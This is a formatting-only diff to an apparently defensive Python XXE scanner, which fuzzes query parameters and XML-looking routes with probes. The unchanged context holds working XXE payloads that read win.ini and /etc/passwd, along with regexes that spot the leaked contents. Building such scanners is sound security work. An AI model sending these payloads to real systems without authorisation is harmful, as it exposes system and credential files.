@@ -52,7 +52,9 @@ XXE_PROBES: list[XxePayload] = [
             '<!DOCTYPE nspec [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]>\n'
             "<root><data>&xxe;</data></root>"
         ),
-        expected_pattern=re.compile(r"\[extensions\]|\[fonts\]|; for 16-bit app support", re.IGNORECASE),
+        expected_pattern=re.compile(
+            r"\[extensions\]|\[fonts\]|; for 16-bit app support", re.IGNORECASE
+        ),
         severity=RiskSeverity.CRITICAL,
         description="Local system configuration disclosure (win.ini) via external entity declaration.",
     ),
@@ -74,7 +76,7 @@ XXE_PROBES: list[XxePayload] = [
         content=(
             '<root xmlns:xi="http://www.w3.org/2001/XInclude">\n'
             '<xi:include href="file:///etc/passwd" parse="text"/>\n'
-            '</root>'
+            "</root>"
         ),
         expected_pattern=re.compile(r"root:.*:0:0:|daemon:.*:1:1:", re.IGNORECASE),
         severity=RiskSeverity.CRITICAL,
@@ -157,7 +159,11 @@ async def audit_xxe(
         test_params = {k: v[0] if v else "" for k, v in query_dict.items()}
 
     for param_name, orig_val in test_params.items():
-        if param_name.lower() in XML_CANDIDATE_PARAMETERS or orig_val.strip().startswith("<?xml") or "<" in orig_val:
+        if (
+            param_name.lower() in XML_CANDIDATE_PARAMETERS
+            or orig_val.strip().startswith("<?xml")
+            or "<" in orig_val
+        ):
             for probe in XXE_PROBES:
                 fuzzed_query = dict(test_params)
                 fuzzed_query[param_name] = probe.content
@@ -226,7 +232,20 @@ async def audit_xxe(
 
     # 2. Direct POST Body XXE Probing (if path contains xml/soap/api or content suggests XML handling)
     path_lower = parsed.path.lower()
-    is_xml_route = any(kw in path_lower for kw in ["/xml", "/soap", "/api", "/feed", "/upload", "/import", "/service", ".asmx", ".xml"])
+    is_xml_route = any(
+        kw in path_lower
+        for kw in [
+            "/xml",
+            "/soap",
+            "/api",
+            "/feed",
+            "/upload",
+            "/import",
+            "/service",
+            ".asmx",
+            ".xml",
+        ]
+    )
     is_xml_content = "xml" in response_body.lower() or "<?xml" in response_body
 
     if is_xml_route or is_xml_content:
